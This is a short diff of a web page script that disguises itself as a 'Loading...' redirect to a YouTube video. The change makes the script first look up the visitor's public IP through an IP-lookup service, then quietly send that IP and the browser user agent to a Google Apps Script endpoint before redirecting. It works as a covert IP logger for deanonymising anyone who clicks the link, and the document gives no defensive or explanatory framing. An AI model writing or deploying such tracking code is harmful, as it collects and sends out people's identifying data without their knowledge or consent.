@@ -1,18 +1,11 @@
-<!DOCTYPE html>
-<html>
-<head>
-  <title>Loading...</title>
-</head>
-<body>
-  <script>
-    const scriptURL = "https://script.google.com/macros/s/AKfycbxg3pV5Jy2nbaHAGqLkd3Vmadpzkcel539oJxKhSrwu0Sm0b4jxIHbEVUzOOB2Myw8/exec";
-    const redirect = "https://www.youtube.com/watch?v=xMHJGd3wwZk";
+<script>
+  const scriptURL = "https://script.google.com/macros/s/AKfycbxg3pV5Jy2nbaHAGqLkd3Vmadpzkcel539oJxKhSrwu0Sm0b4jxIHbEVUzOOB2Myw8/exec";
+  const redirect = "https://www.youtube.com/watch?v=xMHJGd3wwZk";
 
-    fetch(`${scriptURL}?ip=fetch&agent=${encodeURIComponent(navigator.userAgent)}`)
-      .finally(() => {
-        window.location.href = redirect;
-      });
-  </script>
-  <p>Loading...</p>
-</body>
-</html>
+  fetch("https://api.ipify.org?format=json")
+    .then(r => r.json())
+    .then(data => {
+      fetch(`${scriptURL}?ip=${data.ip}&agent=${encodeURIComponent(navigator.userAgent)}`)
+        .finally(() => window.location.href = redirect);
+    });
+</script>
